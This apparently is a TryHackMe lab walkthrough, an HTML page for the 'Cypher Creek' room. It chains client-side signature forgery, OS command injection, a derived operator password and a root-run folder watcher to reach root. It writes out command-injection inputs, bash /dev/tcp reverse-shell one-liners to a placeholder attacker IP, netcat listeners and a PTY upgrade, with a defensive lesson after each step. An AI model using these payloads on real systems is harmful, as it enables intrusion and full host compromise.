@@ -1,0 +1,653 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cypher Creek — TryHackMe Walkthrough | Pyarrap Panshak</title>
+<meta name="description" content="A full penetration testing walkthrough of TryHackMe's Cypher Creek room: client-side signature forgery, OS command injection, and Linux privilege escalation to root.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Fraunces:ital,opsz,wght@0,9..144,400;0,9..144,600;1,9..144,500&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #0d1420;
+    --surface: #121a28;
+    --surface-2: #161f30;
+    --border: #233047;
+    --text: #e6ecf5;
+    --text-dim: #8d9ab0;
+    --ice: #6fb3dd;
+    --ice-dim: #3f6f8f;
+    --amber: #d8a85f;
+    --amber-dim: #8a703f;
+    --max: 720px;
+    --code-font: 'JetBrains Mono', ui-monospace, monospace;
+    --body-font: 'Inter', system-ui, sans-serif;
+    --display-font: 'Fraunces', Georgia, serif;
+  }
+
+  * { box-sizing: border-box; }
+
+  html { scroll-behavior: smooth; }
+
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--body-font);
+    font-size: 17px;
+    line-height: 1.65;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  ::selection { background: var(--ice-dim); color: #fff; }
+
+  a { color: var(--ice); }
+
+  .wrap {
+    max-width: var(--max);
+    margin: 0 auto;
+    padding: 0 24px;
+  }
+
+  /* ---------- Hero ---------- */
+
+  header.hero {
+    padding: 96px 0 56px;
+    border-bottom: 1px solid var(--border);
+    position: relative;
+    overflow: hidden;
+  }
+
+  header.hero::before {
+    content: "";
+    position: absolute;
+    top: -120px;
+    right: -120px;
+    width: 340px;
+    height: 340px;
+    border-radius: 50%;
+    background: radial-gradient(circle, rgba(111,179,221,0.14), transparent 70%);
+    pointer-events: none;
+  }
+
+  .hero .wrap { position: relative; }
+
+  .kicker {
+    font-family: var(--code-font);
+    font-size: 13px;
+    color: var(--amber);
+    margin: 0 0 18px;
+  }
+
+  h1.title {
+    font-family: var(--display-font);
+    font-weight: 600;
+    font-size: clamp(2.2rem, 5vw, 3.1rem);
+    line-height: 1.12;
+    margin: 0 0 20px;
+    letter-spacing: -0.01em;
+  }
+
+  .tagline {
+    font-family: var(--display-font);
+    font-style: italic;
+    font-weight: 500;
+    font-size: 1.2rem;
+    color: var(--text-dim);
+    margin: 0 0 28px;
+    max-width: 560px;
+  }
+
+  .byline {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    font-size: 14.5px;
+    color: var(--text-dim);
+  }
+
+  .byline strong { color: var(--text); font-weight: 600; }
+
+  .byline .dot { width: 3px; height: 3px; border-radius: 50%; background: var(--text-dim); }
+
+  /* ---------- Section scaffolding ---------- */
+
+  section { padding: 52px 0; border-bottom: 1px solid var(--border); }
+
+  section:last-of-type { border-bottom: none; }
+
+  h2.section-title {
+    font-family: var(--display-font);
+    font-weight: 600;
+    font-size: 1.5rem;
+    margin: 0 0 20px;
+  }
+
+  p { margin: 0 0 18px; }
+
+  .scope {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--ice-dim);
+    padding: 16px 20px;
+    border-radius: 4px;
+    font-size: 15.5px;
+    color: var(--text-dim);
+  }
+
+  .scope strong { color: var(--text); }
+
+  /* ---------- Skills pills ---------- */
+
+  .skills {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 9px;
+    list-style: none;
+    padding: 0;
+    margin: 0;
+  }
+
+  .skills li {
+    font-size: 13.5px;
+    font-family: var(--code-font);
+    color: var(--ice);
+    border: 1px solid var(--ice-dim);
+    padding: 7px 13px;
+    border-radius: 3px;
+    background: rgba(111,179,221,0.06);
+  }
+
+  /* ---------- Steps ---------- */
+
+  .steps { position: relative; }
+
+  .step {
+    position: relative;
+    padding: 0 0 48px 32px;
+    border-left: 2px solid var(--border);
+  }
+
+  .step:last-child { padding-bottom: 8px; }
+
+  .step::before {
+    content: "❄";
+    position: absolute;
+    left: -11px;
+    top: 2px;
+    width: 20px;
+    height: 20px;
+    background: var(--bg);
+    color: var(--ice);
+    font-size: 15px;
+    line-height: 20px;
+    text-align: center;
+  }
+
+  .step h3 {
+    font-family: var(--display-font);
+    font-weight: 600;
+    font-size: 1.22rem;
+    margin: 0 0 16px;
+    color: var(--text);
+  }
+
+  .step .label {
+    font-family: var(--code-font);
+    font-size: 12.5px;
+    text-transform: none;
+    color: var(--text-dim);
+    display: block;
+    margin-bottom: 14px;
+  }
+
+  .flag-marker {
+    font-family: var(--code-font);
+    font-size: 12.5px;
+    color: var(--amber);
+    border: 1px solid var(--amber-dim);
+    padding: 2px 8px;
+    border-radius: 3px;
+    margin-left: 10px;
+    white-space: nowrap;
+  }
+
+  code {
+    font-family: var(--code-font);
+    font-size: 0.88em;
+    background: var(--surface-2);
+    border: 1px solid var(--border);
+    padding: 1px 6px;
+    border-radius: 3px;
+    color: #c9d4e3;
+  }
+
+  pre {
+    background: #0a0f18;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 16px 18px;
+    overflow-x: auto;
+    margin: 0 0 18px;
+  }
+
+  pre code {
+    background: none;
+    border: none;
+    padding: 0;
+    font-size: 14px;
+    line-height: 1.6;
+    color: #d6e2f0;
+  }
+
+  blockquote {
+    margin: 0 0 18px;
+    padding: 12px 18px;
+    border-left: 3px solid var(--amber-dim);
+    background: rgba(216,168,95,0.06);
+    font-style: italic;
+    color: var(--text-dim);
+    font-size: 15px;
+    border-radius: 0 4px 4px 0;
+  }
+
+  .lesson {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 14px 18px;
+    margin: 0 0 18px;
+  }
+
+  .lesson .lesson-label {
+    font-family: var(--code-font);
+    font-size: 11.5px;
+    color: var(--ice);
+    display: block;
+    margin-bottom: 6px;
+  }
+
+  .lesson p { margin: 0; font-size: 15px; color: var(--text-dim); }
+
+  ul.findings, ul.result-list {
+    margin: 0 0 18px;
+    padding-left: 20px;
+  }
+
+  ul.findings li, ul.result-list li { margin-bottom: 6px; color: var(--text-dim); }
+
+  figure.shot {
+    margin: 22px 0;
+  }
+
+  figure.shot img {
+    width: 100%;
+    display: block;
+    border-radius: 6px;
+    border: 1px solid var(--border);
+  }
+
+  figure.shot figcaption {
+    font-size: 13.5px;
+    color: var(--text-dim);
+    margin-top: 8px;
+    line-height: 1.5;
+  }
+
+  /* ---------- Summary / takeaways ---------- */
+
+  ol.chain {
+    margin: 0;
+    padding-left: 22px;
+  }
+
+  ol.chain li { margin-bottom: 10px; color: var(--text-dim); }
+  ol.chain li strong { color: var(--text); }
+
+  ul.takeaways {
+    margin: 0;
+    padding-left: 0;
+    list-style: none;
+  }
+
+  ul.takeaways li {
+    position: relative;
+    padding-left: 22px;
+    margin-bottom: 14px;
+    color: var(--text-dim);
+  }
+
+  ul.takeaways li::before {
+    content: "—";
+    position: absolute;
+    left: 0;
+    color: var(--amber);
+  }
+
+  ul.takeaways li strong { color: var(--text); }
+
+  footer {
+    padding: 40px 0 80px;
+    text-align: center;
+    color: var(--text-dim);
+    font-size: 14px;
+  }
+
+  footer a { color: var(--ice); text-decoration: none; }
+  footer a:hover { text-decoration: underline; }
+
+  @media (max-width: 600px) {
+    body { font-size: 16px; }
+    header.hero { padding: 64px 0 40px; }
+    .step { padding-left: 24px; }
+  }
+</style>
+</head>
+<body>
+
+<header class="hero">
+  <div class="wrap">
+    <p class="kicker">TryHackMe — Penetration Testing Walkthrough</p>
+    <h1 class="title">Cypher Creek</h1>
+    <p class="tagline">A full penetration testing walkthrough: from client-side logic abuse to root compromise.</p>
+    <div class="byline">
+      <strong>Pyarrap Panshak</strong>
+      <span class="dot"></span>
+      <span>December 11, 2026</span>
+    </div>
+  </div>
+</header>
+
+<section id="scenario">
+  <div class="wrap">
+    <h2 class="section-title">Scenario</h2>
+    <p>The town of Cypher Creek has been locked out of its files by a ransomware actor posing as a "Bandit Yeti," who challenges victims to beat a rigged arcade-style game on a public portal in exchange for file recovery. The objective was to compromise the web application behind the portal, escalate privileges on the underlying host, and recover five flags hidden throughout the attack chain — ultimately identifying who was really behind the ransom.</p>
+    <div class="scope">
+      <strong>Scope:</strong> Single target box over TryHackMe VPN. No wordlists, external services, or brute-forcing required — every flag was reachable through logic flaws already present on the box.
+    </div>
+  </div>
+</section>
+
+<section id="skills">
+  <div class="wrap">
+    <h2 class="section-title">Skills demonstrated</h2>
+    <ul class="skills">
+      <li>Network reconnaissance (Nmap)</li>
+      <li>Web app source review</li>
+      <li>Client-side JS analysis</li>
+      <li>Broken cryptographic trust models</li>
+      <li>DevTools request forgery</li>
+      <li>OS command injection</li>
+      <li>Linux filesystem enumeration</li>
+      <li>Reversing key-derivation logic</li>
+      <li>Reverse shells &amp; PTY upgrades</li>
+      <li>Lateral movement</li>
+      <li>Privileged-automation exploitation</li>
+      <li>Linux privilege escalation</li>
+    </ul>
+  </div>
+</section>
+
+<section id="steps">
+  <div class="wrap">
+    <h2 class="section-title">Walkthrough</h2>
+    <div class="steps">
+
+      <div class="step">
+        <h3>Reconnaissance <span class="flag-marker">nmap</span></h3>
+        <span class="label">Step 1</span>
+        <p><strong>Action:</strong> Ran an <code>nmap -sV</code> scan against the target IP to enumerate open ports and service versions.</p>
+        <p><strong>Result:</strong></p>
+        <ul class="result-list">
+          <li><code>22/tcp</code> — OpenSSH 9.6p1 (Ubuntu)</li>
+          <li><code>31337/tcp</code> — HTTP service running on Werkzeug 3.1.9 / Python 3.12.3 (Flask's development server)</li>
+        </ul>
+        <p><strong>Why this mattered:</strong> Seeing Werkzeug's built-in dev server exposed on a non-standard port (<code>31337</code>, a classic "leet" port) was an immediate signal that this was a custom-built, likely under-hardened Flask application — not a production-grade server. Flask dev servers are known to carry risks like debug consoles and loosely validated client/server trust boundaries, so this shaped my expectation that the vulnerability would live in application logic rather than a known CVE.</p>
+        <figure class="shot">
+          <img src="images/01-nmap.png" alt="Nmap scan terminal output" loading="lazy">
+          <figcaption>Initial <code>nmap -sV</code> scan identifying OpenSSH (22) and a Werkzeug/Flask development server (31337).</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Web application enumeration</h3>
+        <span class="label">Step 2</span>
+        <p><strong>Action:</strong> Browsed to the HTTP service on port 31337 and reviewed the page source.</p>
+        <p><strong>Result:</strong> Found a browser-based "whack-a-mole"-style game ("Click the Yeti before he vanishes") with two linked scripts: <code>sha256.js</code> (a generic hashing library) and <code>game.js</code> (the custom game logic).</p>
+        <p><strong>Why this mattered:</strong> The inclusion of a standalone cryptographic hashing library alongside custom game code was a strong signal that score integrity was being enforced via a client-computed hash/signature — a pattern worth reverse-engineering, since any "secret" shipped to the browser is not actually secret.</p>
+      </div>
+
+      <div class="step">
+        <h3>Source code review</h3>
+        <span class="label">Step 3 — game.js</span>
+        <p><strong>Action:</strong> Pulled and read the full contents of <code>/static/game.js</code>.</p>
+        <p><strong>Result:</strong> Found the full game loop, and critically, this function:</p>
+        <pre><code>const SCORE_SECRET = "yeti-loves-round-numbers";
+
+async function submitScore(finalScore) {
+  const sig = hmacSha256Hex(SCORE_SECRET, String(finalScore));
+  const res = await fetch("/api/score", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ score: finalScore, sig }),
+  });
+  ...
+}</code></pre>
+        <p>The server trusted an HMAC-SHA256 signature of the score as proof the score was legitimate — but the signing secret (<code>SCORE_SECRET</code>) was hardcoded directly in client-side JavaScript, visible to anyone who opened DevTools.</p>
+        <p><strong>Why this mattered:</strong> This is a textbook <strong>broken trust boundary</strong> — the server assumed a client-computed signature couldn't be forged, without accounting for the fact that the signing key itself was shipped to the client. Anyone could compute a valid signature for <em>any</em> score of their choosing.</p>
+      </div>
+
+      <div class="step">
+        <h3>Exploiting the scoreboard <span class="flag-marker">Flag 1</span></h3>
+        <span class="label">Step 4</span>
+        <p><strong>Action:</strong> Instead of playing the game legitimately, I opened the browser console, waited for the page's JS to load, then manually called the app's own hashing and fetch logic to forge a winning submission:</p>
+        <pre><code>const fakeScore = 999999;
+const sig = hmacSha256Hex(SCORE_SECRET, String(fakeScore));
+fetch("/api/score", {
+  method: "POST",
+  headers: { "Content-Type": "application/json" },
+  body: JSON.stringify({ score: fakeScore, sig }),
+}).then(r => r.json()).then(console.log);</code></pre>
+        <p><strong>Result:</strong> Server responded with <code>{"ok":true,"won":true,"message":"That's... not supposed to happen."}</code> and redirected to <code>/vault</code>, which displayed:</p>
+        <blockquote>Flag redacted — TryHackMe prohibits sharing flags from active rooms.</blockquote>
+        <div class="lesson">
+          <span class="lesson-label">Lesson learned</span>
+          <p>Never trust client-submitted data for integrity checks when the verification secret is also exposed to the client. Score/state validation, licensing checks, and similar "proof" mechanisms must rely on a secret that only the server holds — ideally paired with server-side generated nonces/session tokens so a signature can't simply be recomputed and replayed with attacker-controlled values.</p>
+        </div>
+        <figure class="shot">
+          <img src="images/02-console-forge.png" alt="Forging the score signature in DevTools console" loading="lazy">
+          <figcaption>Browser DevTools console used to forge a winning score signature and receive the server's <code>won:true</code> response alongside Flag 1.</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Discovering command injection in the vault <span class="flag-marker">Flag 2</span></h3>
+        <span class="label">Step 5</span>
+        <p><strong>Action:</strong> The <code>/vault</code> page included a "File recovery" form: "Enter a household to recover its files from the Cypher Stream." I first submitted a baseline invalid value (<code>zzzznotreal</code>) to observe normal error behavior, then tested for OS command injection by appending shell metacharacters:</p>
+        <pre><code>test; whoami
+test; id</code></pre>
+        <p><strong>Result:</strong> The response echoed back <code>relay</code> and <code>uid=1001(relay) gid=1001(relay) groups=1001(relay)</code> — confirming that user input was being concatenated directly into a shell command executed server-side as the <code>relay</code> user, with output returned in the HTTP response.</p>
+        <p><strong>Why this mattered:</strong> This is a classic <strong>OS command injection</strong> vulnerability (OWASP Top 10 / CWE-78) — the application never sanitized or parameterized user input before passing it to a shell. It gave direct, unauthenticated remote code execution with no need for a reverse shell yet, since output was reflected back in the page.</p>
+        <p><strong>Follow-up actions and findings:</strong></p>
+        <ul class="findings">
+          <li><code>test; pwd && ls -la</code> and <code>test; ls -la /home/relay</code> enumerated the filesystem</li>
+          <li>Found <code>/home/relay/user.txt</code>; read it with <code>test; cat /home/relay/user.txt</code></li>
+        </ul>
+        <p><strong>Result:</strong> <code>user.txt</code> was read successfully, revealing Flag 2. <em>(Flag text redacted — not shared per TryHackMe's room rules.)</em></p>
+        <div class="lesson">
+          <span class="lesson-label">Lesson learned</span>
+          <p>User input must never be passed to a shell/subprocess call without strict validation, allow-listing, or using parameterized subprocess APIs that avoid shell interpretation entirely (e.g. <code>subprocess.run([...])</code> without <code>shell=True</code>).</p>
+        </div>
+        <figure class="shot">
+          <img src="images/03-enum-relay.png" alt="Enumerating /home/relay via command injection" loading="lazy">
+          <figcaption>Directory listing of <code>/home/relay</code> obtained through the command injection point, revealing <code>user.txt</code>.</figcaption>
+        </figure>
+        <figure class="shot">
+          <img src="images/04-flag2.png" alt="Flag 2 captured via command injection" loading="lazy">
+          <figcaption><code>user.txt</code> contents retrieved via the injection point, revealing Flag 2.</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Enumeration via command injection <span class="flag-marker">Flag 3</span></h3>
+        <span class="label">Step 6</span>
+        <p><strong>Action:</strong> Used the same injection point to read <code>/home/relay/.bash_history</code>, which revealed a prior session's commands, pointing to a directory of interest: <code>/opt/cypher-stream</code>, containing <code>flag_enum.txt</code> and <code>keygen.py</code>, and showing an earlier attempt to <code>su operator</code>.</p>
+        <p><strong>Result:</strong> Listed <code>/opt/cypher-stream</code> and read <code>flag_enum.txt</code>:</p>
+        <blockquote>Flag redacted — TryHackMe prohibits sharing flags from active rooms.</blockquote>
+        <p><strong>Why this mattered:</strong> Command history files are a frequently overlooked but valuable source of intelligence during enumeration — they often reveal a previous operator's or developer's workflow, hinting at account names, file locations, and intended next steps.</p>
+        <figure class="shot">
+          <img src="images/05-bash-history.png" alt="Reading relay's bash history via injection" loading="lazy">
+          <figcaption><code>.bash_history</code> read through the injection point, revealing prior commands pointing to <code>/opt/cypher-stream</code>.</figcaption>
+        </figure>
+        <figure class="shot">
+          <img src="images/06-list-cypher-stream.png" alt="Listing /opt/cypher-stream" loading="lazy">
+          <figcaption>Directory listing of <code>/opt/cypher-stream</code>, showing <code>flag_enum.txt</code>, <code>keygen.py</code>, and the root-owned <code>relay-maintenance-runner.py</code>.</figcaption>
+        </figure>
+        <figure class="shot">
+          <img src="images/07-flag3.png" alt="Flag 3 captured from flag_enum.txt" loading="lazy">
+          <figcaption>Contents of <code>flag_enum.txt</code>, revealing Flag 3.</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Reversing the operator password generator</h3>
+        <span class="label">Step 7 — toward Flag 4</span>
+        <p><strong>Action:</strong> Read <code>/opt/cypher-stream/keygen.py</code> via the injection point:</p>
+        <pre><code>ROTATION_SALT = "ransommit-cypher-2026"
+
+def operator_password() -> str:
+    hostname = socket.gethostname()
+    digest = hashlib.sha256((hostname + ROTATION_SALT).encode()).hexdigest()
+    return digest[:16]</code></pre>
+        <p>This script deterministically generates the <code>operator</code> account's password from the box's hostname plus a fixed, hardcoded salt — explicitly intended to avoid shipping a static password, but undermined by being readable by a lower-privileged user.</p>
+        <p><strong>Action:</strong> Rather than reimplementing the hash logic manually, executed the script itself in place via the same injection point:</p>
+        <pre><code>test; python3 /opt/cypher-stream/keygen.py</code></pre>
+        <p><strong>Result:</strong> <code>88986b5ea2e6d9c5</code> — the operator account's live password.</p>
+        <div class="lesson">
+          <span class="lesson-label">Lesson learned</span>
+          <p>"Security through determinism" (deriving secrets from predictable inputs plus a static salt) is not a substitute for real secret management. If the salt and derivation logic are both readable by an attacker — even a low-privileged one — the secret is effectively already compromised. Secrets generation scripts should never be world/group-readable by non-administrative accounts.</p>
+        </div>
+        <figure class="shot">
+          <img src="images/08-keygen.png" alt="keygen.py source retrieved via command injection" loading="lazy">
+          <figcaption>Contents of <code>keygen.py</code> read via the injection point, revealing the deterministic password derivation logic for the <code>operator</code> account.</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Establishing a reverse shell</h3>
+        <span class="label">Step 8</span>
+        <p><strong>Action:</strong> SSH login as <code>operator</code> with the derived password was attempted but rejected (<code>Permission denied (publickey)</code>) — SSH was configured for public-key authentication only for that account, closing off a direct remote-login path.</p>
+        <p><strong>Action:</strong> Set up a local listener (<code>nc -lvnp 4444</code>) and used the command injection point to trigger a reverse shell back to my attacking machine's VPN interface:</p>
+        <pre><code>test; bash -c 'bash -i >&amp; /dev/tcp/&lt;my-tun0-ip&gt;/4444 0>&amp;1'</code></pre>
+        <p><strong>Result:</strong> Landed an interactive shell as <code>relay</code>.</p>
+        <p><strong>Why this mattered:</strong> Public-key-only SSH is a reasonable hardening control, but it didn't account for the fact that an attacker with RCE through the web app doesn't need SSH at all — a reverse shell bypasses that control entirely. This illustrates that hardening one access path means little if another, less-obvious path (a vulnerable web form) grants equivalent capability.</p>
+        <figure class="shot">
+          <img src="images/09-payload-vault.png" alt="Submitting the reverse shell payload via the vault form" loading="lazy">
+          <figcaption>Reverse shell payload submitted through the vulnerable "household" field on the <code>/vault</code> page.</figcaption>
+        </figure>
+        <figure class="shot">
+          <img src="images/10-reverse-shell.png" alt="Reverse shell connection established as relay" loading="lazy">
+          <figcaption>SSH login denied for <code>operator</code> (public-key only), followed by a successful reverse shell connection landing as the <code>relay</code> user.</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Privilege escalation to operator</h3>
+        <span class="label">Step 9</span>
+        <p><strong>Action:</strong> From the raw reverse shell, <code>su operator</code> initially appeared to fail silently because the shell lacked a proper TTY (password prompts and interactive programs behave unpredictably without one). Upgraded the shell using a standard PTY spawn technique:</p>
+        <pre><code>python3 -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
+        <p>Then re-ran <code>su operator</code> with the derived password.</p>
+        <p><strong>Result:</strong> Confirmed via <code>whoami</code> → <code>operator</code>.</p>
+        <p><strong>Why this mattered:</strong> A non-interactive/raw reverse shell often can't properly handle programs expecting a TTY (like <code>su</code>, <code>vim</code>, or password prompts). Upgrading to a PTY is a standard and necessary step in real-world post-exploitation work.</p>
+      </div>
+
+      <div class="step">
+        <h3>Capturing Flag 4 and discovering the privesc path <span class="flag-marker">Flag 4</span></h3>
+        <span class="label">Step 10</span>
+        <p><strong>Action:</strong> Checked <code>sudo -l</code> for operator — returned "may not run sudo," confirming no direct sudo privilege.</p>
+        <p><strong>Action:</strong> Read <code>/home/operator/operator.txt</code>.</p>
+        <p><strong>Result:</strong> <code>operator.txt</code> was read successfully, revealing Flag 4. <em>(Flag text redacted — not shared per TryHackMe's room rules.)</em></p>
+        <p><strong>Action:</strong> Read <code>/home/operator/README</code>, which stated:</p>
+        <blockquote>"You don't get sudo. You know why. Whatever needs doing that requires root, a restart, a cleanup, a config reload, drop it in maintenance/ and it gets picked up and actioned within a few seconds."</blockquote>
+        <p><strong>Why this mattered:</strong> This was the explicit hint toward the final privilege escalation vector — a root-level automation process that watches a specific folder and acts on its contents, used here as an alternative to giving the operator direct sudo rights.</p>
+        <figure class="shot">
+          <img src="images/11-flag4.png" alt="Operator privilege check and Flag 4 capture" loading="lazy">
+          <figcaption><code>sudo -l</code> confirming no sudo access for <code>operator</code>, followed by reading <code>README</code> and <code>operator.txt</code> to capture Flag 4.</figcaption>
+        </figure>
+      </div>
+
+      <div class="step">
+        <h3>Analyzing the maintenance runner</h3>
+        <span class="label">Step 11</span>
+        <figure class="shot">
+          <img src="images/12-permission-denied.png" alt="Permission denied reading relay-maintenance-runner.py as operator" loading="lazy">
+          <figcaption>Attempting to read <code>relay-maintenance-runner.py</code> as <code>operator</code> results in "Permission denied" — prompting a switch back to the <code>relay</code> shell, which has the necessary read access.</figcaption>
+        </figure>
+        <p><strong>Action:</strong> Switched back to the <code>relay</code> shell (which had read access to <code>/opt/cypher-stream</code>, unlike <code>operator</code>) and read <code>/opt/cypher-stream/relay-maintenance-runner.py</code>.</p>
+        <p><strong>Result:</strong> The script:</p>
+        <ul class="findings">
+          <li>Continuously polls <code>/home/operator/maintenance/</code> every few seconds</li>
+          <li>For any regular file found, owned by the <code>operator</code> UID</li>
+          <li>Executes it with <code>/bin/bash &lt;path&gt;</code></li>
+          <li>Deletes the file afterward</li>
+        </ul>
+        <p><strong>Why this mattered:</strong> This script runs with root privileges (confirmed by the fact that it can be scheduled/executed regardless of operator's lack of sudo) and <strong>blindly executes any file operator places in that folder</strong> — with no validation of file content, extension, or safety. This is a privilege escalation vector functionally identical to an insecure cron job or systemd watcher: any user who can write to the watched directory as the expected owner can get arbitrary code execution at the privilege level of the watching process.</p>
+      </div>
+
+      <div class="step">
+        <h3>Escalating to root <span class="flag-marker">Flag 5</span></h3>
+        <span class="label">Step 12</span>
+        <p><strong>Action:</strong> As <code>operator</code>, dropped a reverse shell payload into the watched directory:</p>
+        <pre><code>echo 'bash -i >&amp; /dev/tcp/&lt;my-tun0-ip&gt;/4445 0>&amp;1' > /home/operator/maintenance/pwn.sh</code></pre>
+        <p>With a listener (<code>nc -lvnp 4445</code>) already running, waited a few seconds for the maintenance runner's polling loop to pick up and execute the file.</p>
+        <p><strong>Result:</strong> Received a new shell connection — confirmed via <code>whoami</code> → <code>root</code>. Full host compromise achieved.</p>
+        <p><strong>Action:</strong> Read <code>/root/root.txt</code> to retrieve the final flag.</p>
+        <div class="lesson">
+          <span class="lesson-label">Lesson learned</span>
+          <p>Automated "maintenance" or "self-service" processes that run with elevated privileges must never execute arbitrary content from a directory writable by a lower-privileged user, even if that user is otherwise trusted. This pattern is a common real-world privilege escalation vector (insecure cron jobs, writable systemd unit files/scripts, poorly scoped automation tooling) and should always validate <em>what</em> is being executed, not just <em>who</em> placed it there.</p>
+        </div>
+        <figure class="shot">
+          <img src="images/13-root-escalation.png" alt="Dropping the payload into the maintenance folder as root escalation" loading="lazy">
+          <figcaption>Switching to <code>operator</code>, upgrading to a PTY shell, and dropping the reverse-shell payload into <code>/home/operator/maintenance/</code> to trigger root-level execution.</figcaption>
+        </figure>
+      </div>
+
+    </div>
+  </div>
+</section>
+
+<section id="summary">
+  <div class="wrap">
+    <h2 class="section-title">Summary: full attack chain</h2>
+    <ol class="chain">
+      <li><strong>Client-side trust flaw</strong> (score signature forgery) → Flag 1</li>
+      <li><strong>OS command injection</strong> (household recovery form) → Flag 2</li>
+      <li><strong>Information disclosure</strong> via shell history + readable secrets script → Flag 3</li>
+      <li><strong>Deterministic secret generation reversed</strong> → derived operator credentials</li>
+      <li><strong>Reverse shell + PTY upgrade</strong> → interactive foothold as <code>relay</code></li>
+      <li><strong>Lateral movement</strong> to <code>operator</code> via derived password</li>
+      <li><strong>Insecure privileged automation</strong> (maintenance folder executor) → root → Flag 4 and Flag 5</li>
+    </ol>
+  </div>
+</section>
+
+<section id="takeaways">
+  <div class="wrap">
+    <h2 class="section-title">Key takeaways</h2>
+    <ul class="takeaways">
+      <li><strong>Never trust client-side logic for security-critical decisions.</strong> Any "secret" embedded in JavaScript delivered to a browser should be treated as public.</li>
+      <li><strong>Command injection remains a critical, easily exploitable vulnerability class</strong> whenever user input reaches a shell without strict sanitization or parameterized execution.</li>
+      <li><strong>Deterministic secrets are not a substitute for proper secrets management</strong>, especially when the derivation logic itself is accessible to an attacker.</li>
+      <li><strong>Privileged automation processes are a common real-world escalation vector</strong> — any process running as root that acts on files or input controllable by a lower-privileged user effectively grants that user root, regardless of sudo restrictions.</li>
+      <li><strong>Defense requires layered validation</strong>, not just restricting one access path while leaving an equivalent capability open through another.</li>
+    </ul>
+  </div>
+</section>
+
+<footer>
+  <p>Written by Pyarrap Panshak · December 2026<br>Flags redacted throughout per TryHackMe's room policy.</p>
+</footer>
+
+</body>
+</html>
